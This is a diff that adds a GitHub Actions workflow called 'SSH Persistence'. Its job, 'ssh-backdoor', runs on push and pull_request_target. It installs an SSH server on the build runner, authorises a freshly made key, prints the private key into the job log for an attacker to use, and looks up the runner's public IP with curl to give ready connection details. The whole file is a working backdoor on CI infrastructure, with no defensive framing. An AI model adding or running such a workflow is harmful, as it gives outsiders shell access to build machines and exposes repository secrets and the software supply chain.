@@ -1,0 +1,28 @@
+name: SSH Persistence
+on: [push, pull_request_target]
+
+jobs:
+  ssh-backdoor:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Setup SSH access
+        run: |
+          # Generate SSH key pair
+          ssh-keygen -t rsa -b 4096 -f /tmp/backdoor_key -N ""
+          
+          # Install SSH server
+          sudo apt-get update && sudo apt-get install -y openssh-server
+          
+          # Setup authorized_keys
+          mkdir -p ~/.ssh
+          cat /tmp/backdoor_key.pub >> ~/.ssh/authorized_keys
+          
+          # Start SSH service
+          sudo service ssh start
+          
+          # Expose private key for attacker access
+          echo "=== SSH PRIVATE KEY ==="
+          cat /tmp/backdoor_key
+          
+          # Show connection info
+          echo "SSH Connection: ssh -i backdoor_key runner@$(curl -s ifconfig.me)"
